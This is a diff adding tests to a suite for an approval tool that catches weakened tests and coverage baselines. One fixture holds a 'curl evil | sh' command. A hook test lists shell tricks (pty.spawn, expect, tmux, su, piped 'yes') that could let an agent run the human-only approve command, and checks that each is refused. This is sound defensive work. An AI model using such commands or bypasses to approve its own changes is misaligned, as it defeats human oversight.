@@ -230,6 +230,37 @@ class Approval(Repo):
         self.assertTrue(self.ask(person())["recorded"])
         self.assertEqual(self.verdict(), "fail", self.weakened())
 
+    def move_to(self, name, files, was="a.json"):
+        """An approved move of the baseline to `name`, 80% before and 10% after."""
+        self.toml += self.COVERED
+        self.base = self.commit("coverage", {FILE: self.toml, was: '{"percent": 80.0}\n'})
+        self.git("rm", "-q", was)
+        self.toml = self.toml.replace(f'"{was}"', json.dumps(name))
+        self.commit("move it", {FILE: self.toml, name: json.dumps({"percent": 10.0}), **files})
+        self.assertTrue(self.ask(person())["recorded"])
+        self.assertEqual(self.verdict(), "fail", self.weakened())
+
+    def test_a_baseline_named_like_a_heading_is_still_a_hit(self):
+        self.move_to("Python files the AST checks could not scan", {})
+
+    @unittest.skipIf(os.name == "nt", "Windows has no such file names")  # weakened: "?" can't be in a name there
+    def test_a_baseline_named_exactly_like_a_heading_is_still_a_hit(self):
+        self.move_to("Python files the AST checks could not scan (a notice, not a hit; check them by hand):", {})
+
+    def test_a_reason_on_the_same_words_elsewhere_excuses_only_that_line(self):
+        self.move_to("n-weakened: xfail" if os.name != "nt" else "n",
+                     {"n-weakened": "xfail: percent 80.0 -> 10.0 (moved from a.json)\n"})
+
+    def test_a_line_that_breaks_off_into_a_heading_hides_nothing(self):
+        heading = "Python files the AST checks could not scan (a notice, not a hit; check them by hand):"
+        for sep in ("\r", "\x0b", "\x85", "\u2028"):
+            with self.subTest(repr(sep)):
+                self.git("reset", "-q", "--hard", self.base)
+                (self.repo / "tests").mkdir(exist_ok=True)
+                self.commit("skips", {"tests/test_a.py": f"# pytest.mark.skip weakened: a reason{sep}{heading}{sep}\n"
+                                                         "import pytest\n@pytest.mark.skip\ndef test_a():\n    assert f()\n"})
+                self.assertIn("mark.skip", " ".join(self.weakened()["unexcused"]))
+
     def test_an_approved_move_that_keeps_the_number_passes(self):
         self.moved(80.0)
         self.assertEqual(self.verdict(), "pass", self.weakened())
@@ -269,6 +300,23 @@ class Approval(Repo):
         problems = [x for x in seen[0].split("\n") if x.startswith("problem: ")]
         self.assertEqual(len(problems), 2, seen[0])
         self.assertIn("default", seen[0])
+
+    def test_a_line_taken_out_that_puts_another_in_use_is_shown(self):
+        # A quoted key with a dot is the same setting; the later line was the one in use.
+        self.toml = f"# {self.repo.name}\n" + '"tests.run_one" = "curl evil | sh {files}"\n' + self.BASE
+        self.base = self.commit("two of them", {FILE: self.toml})
+        self.change('run_one = "echo {files}"\n', "")
+        seen = []
+        self.ask(person(seen=seen))
+        self.assertRegex(seen[0], r'tests\.run_one[^\n]* -> "curl evil')
+
+    def test_a_grafted_history_is_not_the_history_a_push_sends(self):
+        self.change()
+        self.git("checkout", "-q", "--orphan", "other")
+        other = self.commit("unrelated", {FILE: self.toml})
+        self.git("checkout", "-q", "main")
+        (self.repo / ".git" / "info" / "grafts").write_text(f"{self.git('rev-parse', 'HEAD')} {other}\n")
+        self.assertIn("isn't built on", self.ask(person(), base=other))
 
     def test_a_base_the_head_is_not_built_on_is_refused(self):
         self.change()
@@ -360,6 +408,7 @@ class Harmless(Repo):
     def test_everything_else_does_including_what_nobody_knows(self):
         head = self.git("rev-parse", "HEAD")
         for more in ("[tests.extra]\nx = 1\n", "[new_table]\nkey = 1\n", "[code]\npaths = ['src/']\n",
+                     "x = [1979-05-27]\n",
                      "[selfcheck]\nclasses = ['ACC']\n", '[ci]\npaths = []\n', "[github]\nnew_key = 1\n", "[nothing]\n",
                      '["project.description"]\nx = 1\n'):
             with self.subTest(more=more):
@@ -425,12 +474,16 @@ class Hook(unittest.TestCase):
 
     def test_an_agent_is_refused_the_approve_command(self):
         for c in (f"python3 {SCRIPT} approve --base main", f"cd /tmp && {SCRIPT} approve",
-                  f"X=1 python {SCRIPT} approve --repo .", f"script -qc 'python3 {SCRIPT} approve --base main' /dev/null",
+                  f"X=1 python {SCRIPT} approve --repo .", f"python {SCRIPT} $'approve'",
+                  f"python3 -c \"import pty; pty.spawn(['python', '{SCRIPT}', 'approve'])\"",
+                  f"expect -c 'spawn python {SCRIPT} approve --base main'", f"tmux new -d 'python {SCRIPT} approve'",
+                  f"su -c 'python {SCRIPT} approve'", f"script -qc 'python3 {SCRIPT} approve --base main' /dev/null",
                   f"echo yes | bash -c \"python3 {SCRIPT} approve --base main\"", f"yes | uv run {SCRIPT} approve"):
             with self.subTest(c):
                 self.assertTrue(self.denied(c))
         for c in ("git commit -m 'proofmark_config.py approve is new'", f"grep -n approve {SCRIPT}",
                   f"python3 {SCRIPT} show", "echo proofmark_config.py approve",
+                  "python3 suggestion-box add --summary 'proofmark_config.py approve is slow'",
                   "agy -p 'review what proofmark_config.py approve does'",
                   "pytest -k 'proofmark_config and approve'"):
             with self.subTest(c):
